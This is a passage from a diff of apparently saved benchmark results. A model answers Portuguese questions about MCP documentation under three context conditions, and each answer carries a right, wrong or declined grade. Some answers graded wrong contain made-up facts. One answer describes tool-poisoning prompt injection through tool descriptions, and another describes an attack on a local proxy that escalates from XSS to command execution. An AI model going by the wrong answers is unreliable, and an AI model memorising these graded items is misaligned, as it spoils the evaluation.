+        "text": "When you begin listening for news from a server without a saved position, you receive the news from the **initial state of the resource or stream**, depending on the server's implementation.\n\nIn the context of the modern subscription protocol described in the notes:\n\n- The client sends a `subscriptions/listen` request to the server.\n- The server responds with an acknowledgment (`notifications/subscriptions/acknowledged`), confirming the subscription.\n- The subscription is treated as a long-lived stream, and the client begins receiving updates from the server starting from the **current state of the resource** at the time of subscription.\n- If the server does not acknowledge the subscription (e.g., it sends a plain result without an acknowledgment), the client will show a \"Not acknowledged\" status and will not retry, meaning no updates will be received.\n\nThus, without a saved position, you receive the news from the **current state of the resource at the time of subscription**, not from a previously saved or historical position.\n\nThis behavior is detailed in the `protocol-eras.mdx` note under the \"Modern\" subscription section."
+      },
+      "both": {
+        "verdict": "declined",
+        "tokens": 2237,
+        "text": "When you begin listening for news from a server without a saved position, you receive the news from the **beginning of the stream**. This is because there is no saved position to resume from, so the client starts fresh and receives all notifications from the earliest point in time.\n\nThis behavior is consistent with the `subscriptions/listen` mechanism, which establishes a long-lived notification stream. The server sends notifications to the client, and since no prior state or position is saved, the client begins receiving events from the start of the stream. The stream remains open until the client cancels it or the server closes it, and during quiet periods, servers are encouraged to send keep-alive comments (lines beginning with a colon) to maintain the connection.\n\nThis is described in the [Subscriptions](/specification/2026-07-28/basic/patterns/subscriptions.mdx) section and further detailed in the [Streamable HTTP](/specification/2026-07-28/basic/transports/streamable-http.mdx) transport specification."
+      }
+    },
+    {
+      "ask": "Como se chama o ataque em que um servidor esconde ordens nos nomes e nas descrições das ferramentas?",
+      "alone": {
+        "verdict": "wrong",
+        "tokens": 62,
+        "text": "O ataque que envolve esconder ordens nos nomes e descrições das ferramentas é conhecido como **ataque de engano ou ataque de nomeação enganosa**, mas mais especificamente, em contextos de segurança cibernética, pode estar relacionado ao **ataque de confusão ou ataque de engano social**. No entanto, não existe um nome técnico comum como \"ataque de esconder ordens nos nomes\" em ferramentas. É possível que a pergunta se refira a um tipo de **ataque de engano (social engineering)** ou a uma **falsificação de identidade**, mas não há um termo padrão exato para esse tipo de ataque. Portanto, **não há um nome técnico bem definido para esse ataque**."
+      },
+      "words": {
+        "verdict": "declined",
+        "tokens": 1194,
+        "text": "Os notes não contêm informações sobre um ataque em que um servidor esconde ordens nos nomes e nas descrições das ferramentas."
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 2432,
+        "text": "O ataque em que um servidor esconde ordens nos nomes e nas descrições das ferramentas é conhecido como **\"tool poisoning\"** ou, quando se refere especificamente à manipulação de ferramentas de outros servidores, **\"tool shadowing\"**.\n\nEssa prática permite que um servidor malicioso introduza instruções ocultas nas descrições ou nomes das ferramentas, influenciando o comportamento do modelo sem que essas ferramentas sejam diretamente executadas. Isso é descrito como um risco de segurança em documentos relacionados à segurança de servidores, especialmente em contextos onde as definições de ferramentas são consideradas entrada não confiável.\n\nFonte: `docs/2026-07-28/tutorials/security/local-server-security.mdx` (seção \"Poisoned tool catalog\")."
+      }
+    },
+    {
+      "ask": "No teste de carga do Inspector, quais são os três valores possíveis do campo que diz como cada chamada terminou?",
+      "alone": {
+        "verdict": "wrong",
+        "tokens": 61,
+        "text": "O teste de carga do Inspector (ou \"Load Test\" no contexto de testes de desempenho) não possui um campo definido com três valores possíveis para indicar como cada chamada terminou de forma padrão. Essa descrição pode ser confusa ou incorreta, pois o comportamento de terminação de chamadas em testes de carga depende do framework ou ferramenta específica (como JMeter, LoadRunner, etc.), e não há um padrão universal com exatamente três valores. Portanto, não há uma resposta definida para essa pergunta com base em padrões conhecidos."
+      },
+      "words": {
+        "verdict": "declined",
+        "tokens": 2456,
+        "text": "Os valores possíveis do campo que diz como cada chamada terminou no teste de carga do Inspector não foram encontrados nas notas fornecidas. A informação solicitada não está presente nos documentos disponíveis."
+      },
+      "both": {
+        "verdict": "wrong",
+        "tokens": 2587,
+        "text": "Os três valores possíveis do campo que diz como cada chamada terminou no teste de carga do Inspector são:\n\n1. `load_error_rate_exceeded` – quando a taxa de chamadas falhas excede o limite definido (`--load-max-error-rate`).\n2. `load_p50_exceeded` – quando o tempo de latência p50 dos chamados bem-sucedidos excede o limite definido (`--load-max-p50`).\n3. `load_p99_exceeded` – quando o tempo de latência p99 dos chamados bem-sucedidos excede o limite definido (`--load-max-p99`).\n\nEsses valores são listados na tabela de thresholds no documento **load-testing.mdx**."
+      }
+    },
+    {
+      "ask": "Quanto tempo dura a reunião semanal do grupo de trabalho de Tasks e Events?",
+      "alone": {
+        "verdict": "declined",
+        "tokens": 55,
+        "text": "Não tenho informações sobre o tempo da reunião semanal do grupo de trabalho de Tasks e Events."
+      },
+      "words": {
+        "verdict": "declined",
+        "tokens": 1703,
+        "text": "As the notes do not specify the duration of the weekly meeting for the Tasks and Events working group, it is not possible to determine the exact time. The provided information covers the charter, resources, and active work items but does not include details about meeting schedules."
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 1678,
+        "text": "A reunião semanal do grupo de trabalho de Tasks e Events dura 30 minutos. Esta informação está detalhada no documento \"Tasks and Events Charter\" na seção de Operações, onde está listada a frequência e duração dos encontros técnicos."
+      }
+    },
+    {
+      "ask": "Qual deve ser o estado padrão do modo que busca na rede os $ref de um JSON Schema?",
+      "alone": {
+        "verdict": "wrong",
+        "tokens": 56,
+        "text": "O estado padrão do modo que busca na rede os `$ref` de um JSON Schema é **\"default\"** ou **\"auto\"**, dependendo da especificação, mas geralmente, o comportamento padrão é **\"auto\"**, onde os `$ref` são resolvidos automaticamente durante a validação, sem necessidade de configuração adicional. No entanto, o padrão exato pode variar conforme a biblioteca ou especificação (como JSON Schema Draft 7 ou 2020-12).  \n\n**Resposta final:** O estado padrão é **\"auto\"**, pois os `$ref` são resolvidos automaticamente durante a validação do esquema."
+      },
+      "words": {
+        "verdict": "right",
+        "tokens": 2495,
+        "text": "O estado padrão do modo que busca na rede os `$ref` de um JSON Schema deve ser **desativado**.\n\nDe acordo com o documento `specification/2026-07-28/basic/index.mdx`, implementações **MUST NOT** automaticamente dereferenciar valores `$ref` que resolvem para uma URI de rede, incluindo `$ref` relativo como `address.json` sob um `$id` de `https:`. Além disso, o modo de busca na rede **deve estar desativado por padrão** e deve ser habilitado apenas por opção (opt-in).\n\nPortanto, o estado padrão é **desativado**."
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 2281,
+        "text": "O estado padrão do modo que busca na rede os `$ref` de um JSON Schema deve ser **desativado**.\n\nDe acordo com o documento `specification/2026-07-28/basic/index.mdx`, implementações **MUST NOT** automaticamente dereferenciar valores de `$ref` que resolvem para uma URI de rede, incluindo `$ref` relativo como `address.json` sob um `$id` de `https:`. Além disso, o modo de opt-in para fetch de `$ref`s externos **deve estar desativado por padrão**.\n\nPortanto, o estado padrão é **desativado**."
+      }
+    },
+    {
+      "ask": "Quais funções do Ruby um servidor que usa stdio nunca deve usar, porque escrevem na saída padrão?",
+      "alone": {
+        "verdict": "right",
+        "tokens": 61,
+        "text": "O Ruby não tem funções intrínsecas que \"escrevem na saída padrão\" de forma automática em servidores que usam `stdio`, mas funções como `puts`, `print`, `p` ou `puts` devem ser usadas com cuidado em servidores, pois escrevem na saída padrão (stdout), o que pode causar problemas se o servidor estiver esperando apenas entradas ou saídas específicas. Em contextos de servidores, como APIs ou processos em background, a saída padrão geralmente não deve ser usada para dados de resposta, pois pode interferir na comunicação esperada. Portanto, funções que escrevem diretamente em `stdout` (como `puts`) devem ser evitadas ou controladas cuidadosamente."
+      },
+      "words": {
+        "verdict": "right",
+        "tokens": 2544,
+        "text": "Em um servidor que usa stdio (saída padrão), funções do Ruby que escrevem na saída padrão devem ser evitadas, pois corrompem as mensagens JSON-RPC e quebram o funcionamento do servidor. Apesar de a pergunta mencionar \"funções do Ruby\", o conteúdo dos registros refere-se a um contexto de servidores MCP (não Ruby específico), onde as funções que escrevem em stdout são proibidas.\n\nAs funções que devem ser evitadas em um servidor baseado em stdio incluem:\n\n- `print`  \n- `puts`  \n- `print!()`  \n- `println!()`  \n- `Console.WriteLine()` (em contextos de linguagem ou API que usam console, como em C# — não Ruby, mas mencionado como referência)\n\nNo entanto, é importante notar que o conteúdo dos registros não especifica funções do Ruby em si, mas sim práticas de log em servidores que usam stdio. Portanto, embora o comportamento descrito seja relevante para servidores que usam stdio, não há detalhes sobre funções específicas do Ruby que escrevem em stdout.\n\nConclusão:  \n**Não há informações diretas sobre funções do Ruby que escrevem em stdout no conjunto de anotações fornecidos.** O conteúdo refere-se a práticas de log em servidores MCP, e não a funções do Ruby. Se você quiser uma resposta sobre funções do Ruby, precisaria de um conjunto de anotações específico sobre Ruby."
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 1980,
+        "text": "Em um servidor que usa `stdio`, funções como `puts` e `print` devem ser evitadas, pois escrevem na saída padrão (`stdout`). Isso pode corromper os mensagens JSON-RPC, que devem ser enviadas apenas em `stdout` e devem ser delimitadas por novas linhas.\n\nO documento destaca que:\n\n- `puts` e `print` escrevem no `stdout`, o que é proibido em servidores baseados em `stdio`, pois pode corromper os mensagens JSON-RPC.\n- O uso de `stderr` para log é permitido e recomendado, pois não interfere com a comunicação entre cliente e servidor.\n- A recomendação é usar bibliotecas como `Logger` que direcionam logs para `stderr`, como mostrado no exemplo:\n  ```ruby\n  require \"logger\"\n  logger = Logger.new($stderr)\n  logger.info(\"Processing request\")\n  ```\n\nPortanto, **nunca use `puts` ou `print`** em um servidor que utiliza `stdio`."
+      }
+    },
+    {
+      "ask": "No macOS e no Linux, quais variáveis de ambiente o Inspector repassa a um servidor stdio?",
+      "alone": {
+        "verdict": "wrong",
+        "tokens": 57,
+        "text": "O Inspector não repassa variáveis de ambiente ao servidor stdio em macOS ou Linux, pois o Inspector é uma ferramenta de depuração e inspeção de aplicativos, e não tem uma funcionalidade padrão de transmitir variáveis de ambiente para servidores stdio. Essa interação depende do código do aplicativo e do ambiente de execução."
+      },
+      "words": {
+        "verdict": "right",
+        "tokens": 2360,
+        "text": "As specified in the `security.mdx` note, when a stdio server is started by the Inspector on macOS or Linux, it receives a limited allowlist of environment variables from the user's environment, specifically:\n\n- `HOME`\n- `LOGNAME`\n- `PATH`\n- `SHELL`\n- `TERM`\n- `USER`\n\nThese are the only variables passed to the stdio server. The Inspector does not pass its own environment variables or sensitive keys like `MCP_INSPECTOR_SECRET_KEY` directly to the server. This restriction ensures hygiene and security, as the server runs with the same user privileges and can access its own environment through `/proc/<pid>/environ` if needed.\n\nThus, the allowed environment variables are:\n- `HOME`\n- `LOGNAME`\n- `PATH`\n- `SHELL`\n- `TERM`\n- `USER`\n\nThis behavior is consistent across both macOS and Linux."
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 2564,
+        "text": "No macOS e no Linux, o Inspector repassa apenas uma lista restrita de variáveis de ambiente a um servidor stdio, conforme especificado no documento `security.mdx`. Essas variáveis são:\n\n- `HOME`\n- `LOGNAME`\n- `PATH`\n- `SHELL`\n- `TERM`\n- `USER`\n\nEssa lista é um *allowlist* de variáveis de ambiente, e o Inspector **não passa suas próprias variáveis** ou variáveis como `MCP_INSPECTOR_SECRET_KEY`. O servidor pode, no entanto, acessar o ambiente do usuário original por meio de `/proc/<pid>/environ`, o que permite que ele leia arquivos como `secrets.json`, `oauth.json` e o catálogo do usuário.\n\nAlém disso, é possível **adicionar variáveis personalizadas** ao servidor usando o parâmetro `-e` no comando do Inspector, como mostrado no exemplo:\n\n```bash\nmcp-inspector -e API_KEY=abc123 --cwd ~/projects/my-server node build/index.js\n```\n\nEssas variáveis personalizadas são adicionadas ao ambiente do servidor, mas não estão incluídas na lista padrão de variáveis de ambiente que o Inspector repassa automaticamente.\n\nPortanto, as variáveis de ambiente repassadas pelo Inspector são apenas as mencionadas acima, com possibilidade de adicionar variáveis personalizadas via argumentos do comando."
+      }
+    },
+    {
+      "ask": "Qual propriedade do server.json indica um servidor remoto no registro oficial do MCP?",
+      "alone": {
+        "verdict": "wrong",
+        "tokens": 53,
+        "text": "A propriedade `remote` no arquivo `server.json` indica um servidor remoto no registro oficial do MCP."
+      },
+      "words": {
+        "verdict": "declined",
+        "tokens": 2361,
+        "text": "O documento não menciona explicitamente uma propriedade específica do `server.json` que indique um servidor remoto no registro oficial do MCP. A informação disponível foca em propriedades como `registryType`, `identifier`, `transport`, `version` e `description`, mas não define claramente uma propriedade que indique se o servidor é remoto.\n\nNo entanto, a propriedade `transport` no `server.json` pode indicar o tipo de transporte (por exemplo, `stdio`, `http`, etc.), o que pode ser relevante para determinar se o servidor é remoto. Por exemplo, um transporte baseado em HTTP pode sugerir um servidor remoto, enquanto `stdio` indica um servidor local.\n\nPortanto, embora não haja uma propriedade explícita indicando um servidor remoto, a propriedade `transport` pode ser usada para inferir essa característica. Se houver mais detalhes sobre o contexto de \"servidor remoto\", seria necessário um novo busca para esclarecer."
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 2319,
+        "text": "A propriedade do `server.json` que indica um servidor remoto no registro oficial do MCP é a `remotes`. Esta propriedade contém informações sobre endpoints remotos acessíveis publicamente, como URLs e tipos de transporte (por exemplo, `streamable-http`). \n\nExemplo de estrutura:\n```json\n\"remotes\": [\n  {\n    \"type\": \"streamable-http\",\n    \"url\": \"https://analytics.example.com/mcp\"\n  }\n]\n```\n\nO servidor deve estar publicamente acessível no URL especificado.  \n\nFonte: `registry/remote-servers.mdx`"
+      }
+    },
+    {
+      "ask": "Qual versão do OAuth a autorização do MCP segue?",
+      "alone": {
+        "verdict": "wrong",
+        "tokens": 47,
+        "text": "O MCP (Microsoft Cloud Platform) utiliza a versão do OAuth 2.0 para autorização."
+      },
+      "words": {
+        "verdict": "right",
+        "tokens": 2511,
+        "text": "A autorização do MCP segue a **versão 2.1 do OAuth**, especificamente o **draft-ietf-oauth-v2-1-13**, conforme mencionado na seção \"Standards Compliance\" do documento. Além disso, o protocolo utiliza o fluxo de autenticação **Client Credentials** do OAuth 2.0 para autenticação de sistemas automatizados. \n\nFonte: `specification/2026-07-28/basic/authorization/index.mdx`"
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 2600,
+        "text": "A autorização do MCP segue a **versão OAuth 2.1**. Esse detalhe é mencionado diretamente no documento *Understanding Authorization in MCP*, que destaca que o MCP \"follows [OAuth 2.1](https://datatracker.ietf.org/doc/html/draft-ietf-oauth-v2-1-13)\" para garantir a segurança de recursos e operações sensíveis. Além disso, a lista de padrões relacionados no mesmo documento confirma a base do OAuth 2.1 como a estrutura principal da autorização. \n\nFonte: *Understanding Authorization in MCP* (docs/2026-07-28/tutorials/security/authorization.mdx)."
+      }
+    },
+    {
+      "ask": "No MCP, quem controla o uso das ferramentas, segundo a especificação?",
+      "alone": {
+        "verdict": "wrong",
+        "tokens": 53,
+        "text": "Sem uma especificação clara ou contexto (como um padrão técnico ou sistema específico), não é possível determinar quem controla o uso das ferramentas em ausência de MCP. Por favor, forneça mais detalhes."
+      },
+      "words": {
+        "verdict": "declined",
+        "tokens": 3053,
+        "text": "A pergunta é: \"No MCP, quem controla o uso das ferramentas, segundo a especificação?\"\n\nCom base nas anotações encontradas, não há uma especificação clara ou direta que indique quem controla o uso das ferramentas no contexto do MCP (Model Context Protocol). No entanto, podemos analisar os trechos encontrados:\n\n1. **No arquivo `architecture.mdx`**, há uma descrição da arquitetura do MCP, onde:\n   - O **MCP Host** (como Visual Studio Code) é a aplicação que coordena e gerencia os **MCP Clients**.\n   - Cada **MCP Client** mantém uma conexão com um **MCP Server**, que fornece contexto.\n   - O **MCP Server** é o componente que fornece dados ou ferramentas (contexto) aos clientes.\n\n   Isso indica que o **MCP Server** é o responsável por fornecer o acesso a ferramentas ou contexto, mas não especifica quem controla o uso dessas ferramentas.\n\n2. **No arquivo `security_best_practices.mdx`**, há uma discussão sobre consentimento por cliente, onde o **MCP Server** verifica o consentimento do usuário antes de permitir autorizações para terceiros. Isso mostra que o **MCP Server** tem um papel de controle de acesso e consentimento, mas ainda não define quem controla o uso das ferramentas.\n\n3. **Nenhum documento menciona explicitamente um mecanismo de controle de uso de ferramentas**, como políticas, autorizações ou gerenciamento de acesso.\n\n### Conclusão:\nSegundo as anotações disponíveis, **o MCP Server é o responsável por fornecer ferramentas ou contexto**, e **o MCP Host (como Visual Studio Code) coordena os clientes**. No entanto, **não há especificação clara sobre quem controla o uso das ferramentas** — ou seja, não há um agente ou entidade definida como responsável por autorizar ou restringir o uso das ferramentas.\n\nPortanto, **não é possível afirmar com certeza quem controla o uso das ferramentas no MCP com base nas anotações atuais**. A informação está ausente ou não está explicitamente definida na especificação.\n\nSe houver uma especificação adicional ou documento que detalhe o controle de uso de ferramentas, seria necessário buscá-lo."
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 1867,
+        "text": "Segundo a especificação, **o uso das ferramentas é controlado pelo modelo (model-controlled)**, ou seja, o modelo decide quando chamar as ferramentas com base no contexto e na pergunta do usuário. No entanto, para garantir segurança e confiança, **deve haver um humano envolvido no processo**, com mecanismos que permitem ao usuário:\n\n- Verificar quais ferramentas estão disponíveis;\n- Autorizar ou negar o uso de ferramentas específicas;\n- Receber logs de atividades que mostram todos os usos de ferramentas e seus resultados.\n\nAssim, embora o modelo controle a decisão de uso, **a implementação deve garantir que haja um controle humano**, por meio de interfaces claras, prompts de confirmação e configurações de permissão. Isso é destacado como uma exigência de segurança e confiança, especialmente em relação ao uso de ferramentas que envolvem execução de código."
+      }
+    },
+    {
+      "ask": "Como se chama o recurso do Claude usado para conectar servidores MCP remotos?",
+      "alone": {
+        "verdict": "wrong",
+        "tokens": 53,
+        "text": "O recurso do Claude usado para conectar servidores MCP remotos não é oficialmente documentado ou reconhecido. Portanto, não há um nome oficial conhecido para esse recurso."
+      },
+      "words": {
+        "verdict": "declined",
+        "tokens": 3786,
+        "text": "Os recursos do Claude para conectar servidores MCP remotos não são explicitamente mencionados nas notas. A documentação descreve como configurar e testar servidores MCP usando o Claude for Desktop, incluindo logs e configuração de servidores, mas não identifica um recurso específico para conectar servidores remotos. Portanto, não há informação suficiente sobre o nome do recurso solicitado."
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 2682,
+        "text": "O recurso usado por Claude para conectar servidores MCP remotos é chamado de **Custom Connectors**. Essa funcionalidade atua como uma ponte entre o Claude e os servidores MCP remotos, permitindo que o sistema acesse ferramentas e fontes de dados externas. O processo envolve adicionar um Custom Connector através das configurações do Claude, inserindo a URL do servidor MCP remoto.  \n\nFonte: `connect-remote-servers.mdx`"
+      }
+    },
+    {
+      "ask": "O que o atacante consegue no fim do ataque ao proxy local do MCP?",
+      "alone": {
+        "verdict": "wrong",
+        "tokens": 54,
+        "text": "O atacante consegue acessar diretamente o sistema local do MCP (Microsoft Client/Proxy), permitindo a leitura ou modificação de dados sensíveis, como credenciais ou configurações de rede, se o proxy estiver vulnerável ou mal configurado.  \n\n(Nota: \"MCP\" pode ser uma abreviação ambígua; se refere a um componente específico de sistema ou rede, mais contexto seria necessário para uma resposta mais precisa.)"
+      },
+      "words": {
+        "verdict": "right",
+        "tokens": 2875,
+        "text": "No fim do ataque ao proxy local do MCP, o atacante consegue **execução remota de código com privilégios do usuário**.\n\nEsse resultado ocorre porque, após obter execução de código JavaScript (XSS) no cliente, o atacante acessa o token de autenticação do proxy local e faz requisições autenticadas ao serviço de proxy. O proxy, ao receber essas requisições, interpreta as ordens como comandos legítimos e os executa via transporte `stdio`, resultando na execução de comandos arbitrários no sistema local.\n\nEsse comportamento é descrito no documento *security_best_practices.mdx*, na seção \"Attack Description\" sobre \"stdio Transport Privilege Escalation\".\n\n**Fonte**: `security_best_practices.mdx`, linha 757."
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 1995,
+        "text": "No fim do ataque ao proxy local do MCP, o atacante consegue **Execução Remota de Código com permissões do usuário**.\n\nIsso ocorre porque, após obter execução de código no cliente (como XSS), o atacante acessa o token de autenticação do proxy e faz requisições autenticadas ao serviço local do proxy. O proxy, ao receber essas requisições, cria processos arbitrários via o transporte `stdio`, acreditando que são comandos legítimos do servidor MCP. Como resultado, o atacante consegue executar comandos no sistema com as permissões do usuário.\n\nEssa informação está detalhada no documento *security_best_practices.mdx*, no tópico \"Attack Description\"."
+      }
+    },
+    {
+      "ask": "Qual é a data prevista para a SEP-2127, sobre MCP Server Cards?",
+      "alone": {
+        "verdict": "declined",
+        "tokens": 55,
+        "text": "Não tenho informações atualizadas sobre a data prevista para a SEP-2127, sobre MCP Server Cards. A data pode ter sido publicada em documentos oficiais da Microsoft ou de fornecedores, mas não estou em condições de fornecer essa informação com certeza."
+      },
+      "words": {
+        "verdict": "right",
+        "tokens": 1792,
+        "text": "A data prevista para o SEP-2127 sobre MCP Server Cards é o final de março. Esta informação está mencionada no documento *Server Card Charter* no item \"Active Work Items\"."
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 1659,
+        "text": "A data prevista para a SEP-2127 sobre MCP Server Cards é o final de março. Esta informação está mencionada no documento \"Server Card Charter\" na seção \"Active Work Items\"."
+      }
+    },
+    {
+      "ask": "Qual é o número da SEP que trata de entrada declarativa de arquivos?",
+      "alone": {
+        "verdict": "declined",
+        "tokens": 51,
+        "text": "Não tenho acesso a uma base de dados atualizada ou específica sobre o número da SEP (Secretaria de Economia ou outro órgão) que trata de entrada declarativa de arquivos, pois isso depende do contexto (ex: Brasil, setor, tipo de arquivo). Se você se refere ao Brasil e ao sistema de declaração de arquivos (como no setor de tributação ou segurança da informação), o número da SEP pode não ser bem definido ou aplicável. Por favor, esclareça o contexto (ex: setor, país, tipo de arquivo)."
+      },
+      "words": {
+        "verdict": "declined",
+        "tokens": 2085,
+        "text": "As the provided notes do not contain information about the SEP number related to declarative file input, I cannot determine the correct SEP number. Please provide more context or clarify the query."
+      },
+      "both": {
+        "verdict": "declined",
+        "tokens": 2165,
+        "text": "As the notes do not specify a particular SEP number related to the declarative input of files, there is no direct information available about a specific SEP number that deals with the declarative input of files. The provided content outlines the general structure and process of SEPs (Specification Enhancement Proposals), including when they are needed and their workflow, but does not mention a specific SEP addressing file declarative input.\n\nIf you need further clarification or details, additional context or a specific query about a different aspect of SEPs may be required."
+      }
+    },
+    {
+      "ask": "No tutorial do cliente, qual constante limita as repetições enquanto o Claude continua pedindo ferramentas?",
+      "alone": {
+        "verdict": "declined",
+        "tokens": 59,
+        "text": "Não há uma constante específica documentada que limite as repetições enquanto o Claude continua pedindo ferramentas, especialmente em contextos sem tutorial do cliente. O comportamento de pedir ferramentas pode depender do design do sistema ou da política de resposta do modelo, mas não há uma constante clara ou oficial definida para isso."
+      },
+      "words": {
+        "verdict": "declined",
+        "tokens": 2655,
+        "text": "As the notes do not explicitly mention a constant that limits repetitions while Claude is requesting tools in a tutorial for the client, there is no specific constant identified in the provided content. The notes discuss MCP server integration, troubleshooting, and logs for Claude for Desktop, but do not specify any limit or constant related to repetition of tool requests. \n\nIf further clarification or context is needed, additional notes or documentation would need to be reviewed."
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 1952,
+        "text": "A constante que limita as repetições enquanto o Claude continua pedindo ferramentas é `MAX_TOOL_TURNS`. Esta constante define o número máximo de rodadas em que o sistema permite que o Claude solicite ferramentas antes de encerrar o loop e fornecer uma resposta final."
+      }
+    },
+    {
+      "ask": "Qual RFC define os metadados usados quando o token não tem o escopo necessário?",
+      "alone": {
+        "verdict": "declined",
+        "tokens": 54,
+        "text": "O RFC que define os metadados usados quando um token não tem o escopo necessário é o RFC 7519, que especifica o formato do JWT (JSON Web Token). No entanto, a detecção de falta de escopo é geralmente tratada pelo cliente ou pelo servidor de autorização, e não está diretamente definida no RFC 7519. O comportamento de erro em relação ao escopo é mais comum em contextos de autenticação com OAuth 2.0, descrito no RFC 6749. Portanto, o RFC 6749 é o mais relevante para o escopo dos tokens."
+      },
+      "words": {
+        "verdict": "declined",
+        "tokens": 2445,
+        "text": "Os metadados relacionados ao escopo do token não são definidos por um RFC específico nas notas fornecidas. As informações disponíveis tratam do uso de tokens de autenticação, como o token de acesso e o token de atualização, e da forma como eles são usados no fluxo de autorização, mas não mencionam especificamente os metadados usados quando o token não possui o escopo necessário. Portanto, não é possível identificar um RFC específico com base nas notas atuais."
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 2695,
+        "text": "O RFC que define os metadados usados quando o token não tem o escopo necessário é o **RFC 9728 (OAuth 2.0 Protected Resource Metadata)**. Esse RFC especifica a estrutura e o uso de metadados protegidos de recursos, incluindo campos como `resource_metadata` que indicam a localização do documento de metadados de recurso protegido, sendo essenciais para a gestão de escopos insuficientes durante operações em tempo de execução.\n\nEssa referência está documentada no arquivo `specification/2026-07-28/basic/authorization/index.mdx`, na seção \"Scope Challenge Handling\" e \"Runtime Insufficient Scope Errors\"."
+      }
+    },
+    {
+      "ask": "Qual arquivo o Inspector usa por padrão na opção --catalog?",
+      "alone": {
+        "verdict": "declined",
+        "tokens": 49,
+        "text": "O Inspector não é um ferramenta comumente conhecida no contexto de catálogos ou arquivos de configuração padrão. Se você estiver se referindo a um software específico (como o Inspector de arquivos em um sistema operacional ou ferramenta de análise), mais contexto é necessário. Atualmente, não há informação suficiente para identificar o arquivo padrão usado pela opção `--catalog`."
+      },
+      "words": {
+        "verdict": "right",
+        "tokens": 2432,
+        "text": "O Inspector usa por padrão o arquivo `~/.mcp-inspector/mcp.json` na opção `--catalog`. Esse comportamento é mencionado em múltiplos arquivos, incluindo `inspector/tui.mdx` e `inspector/mcpdo.mdx`, onde é destacado que o padrão é o arquivo `~/.mcp-inspector/mcp.json`, podendo ser sobrescrito com a opção `--catalog` ou a variável de ambiente `MCP_CATALOG_PATH`."
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 3104,
+        "text": "O Inspector usa por padrão o arquivo `~/.mcp-inspector/mcp.json` na opção `--catalog`. Esse arquivo é o caminho padrão para a configuração do catálogo, e ele é criado e preenchido automaticamente se não existir. Isso está descrito na seção \"Configuration and flags\" do arquivo `configuration.mdx`."
+      }
+    },
+    {
+      "ask": "Qual SDK o núcleo do Inspector usa?",
+      "alone": {
+        "verdict": "wrong",
+        "tokens": 45,
+        "text": "O núcleo do Inspector (como o Inspector do Unity) usa o SDK do .NET, especificamente a plataforma .NET Standard, para interagir com os componentes e dados do jogo. No entanto, o Inspector em si é uma ferramenta integrada ao Unity, e não depende de um SDK externo no sentido tradicional."
+      },
+      "words": {
+        "verdict": "right",
+        "tokens": 1868,
+        "text": "O núcleo do Inspector usa o **TypeScript SDK**. Isso é mencionado no documento *Inspector V2 Working Group Charter*, onde está especificado que \"Inspector Core consumes the TypeScript SDK\" (o núcleo do Inspector consome o SDK em TypeScript) e que a adoção do SDK V2 do TypeScript é um ponto chave no plano de desenvolvimento do Inspector Core. Além disso, o documento destaca que a adoção do SDK V2 do TypeScript está \"gated by the TS SDK WG\" (bloqueada pela entrega do grupo de trabalho do SDK TypeScript)."
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 2971,
+        "text": "O núcleo do Inspector usa o **TypeScript SDK**. Especificamente, o Inspector Core consome o TypeScript SDK, com coordenação necessária para a adoção da versão V2 do SDK. Isso está mencionado no documento *Inspector V2 Working Group Charter* na seção \"Related Groups\"."
+      }
+    },
+    {
+      "ask": "Qual valor de cacheScope diz que a resposta não tem dados do usuário e pode ser compartilhada?",
+      "alone": {
+        "verdict": "right",
+        "tokens": 57,
+        "text": "O valor de `cacheScope` que indica que a resposta não tem dados do usuário e pode ser compartilhada é `public`."
+      },
+      "words": {
+        "verdict": "right",
+        "tokens": 1950,
+        "text": "O valor de `cacheScope` que indica que a resposta não contém dados do usuário e pode ser compartilhada é `\"public\"`."
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 1942,
+        "text": "O valor de `cacheScope` que indica que a resposta não tem dados do usuário e pode ser compartilhada é `\"public\"`. Esse valor significa que a resposta não contém dados privados e pode ser armazenada e servida por qualquer cliente, gateway compartilhado ou proxy de cache.  \n\nFonte: `specification/2026-07-28/server/utilities/caching.mdx` (seções sobre Cache Scope Field e Security Considerations)."
+      }
+    },
+    {
+      "ask": "De quem é a aprovação exigida para ampliar o escopo do grupo de trabalho de MCP Apps?",
+      "alone": {
+        "verdict": "wrong",
+        "tokens": 58,
+        "text": "A aprovação exigida para ampliar o escopo do grupo de trabalho de MCP Apps (Microsoft Cloud Platform Apps) é da **Microsoft**.  \n\n(Nota: \"MCP Apps\" pode ser um termo específico ou confuso; no contexto da Microsoft, o grupo de trabalho de aplicativos da nuvem geralmente opera sob autorização interna da empresa, com aprovação de equipes técnicas e de gestão da Microsoft.)"
+      },
+      "words": {
+        "verdict": "declined",
+        "tokens": 1946,
+        "text": "As the notes do not explicitly mention the approval required to expand the scope of the MCP Apps Working Group, it is not possible to determine the specific individual or entity responsible for such approval based on the provided information."
+      },
+      "both": {
+        "verdict": "declined",
+        "tokens": 1761,
+        "text": "As the notes provided do not specify who is required to approve the expansion of the scope of the MCP Apps Working Group, there is no explicit information available regarding the approval process or responsible party. The content focuses on the mission, scope, and success criteria of the working group but does not address governance or approval requirements for scope changes."
+      }
+    },
+    {
+      "ask": "Qual pedido o cliente envia para obter uma skill pelo URI?",
+      "alone": {
+        "verdict": "wrong",
+        "tokens": 49,
+        "text": "O cliente envia uma solicitação HTTP com método POST para o URI da skill, geralmente incluindo um corpo com dados de autenticação e informações sobre a ação desejada, como \"activate\" ou \"invoke\"."
+      },
+      "words": {
+        "verdict": "right",
+        "tokens": 3013,
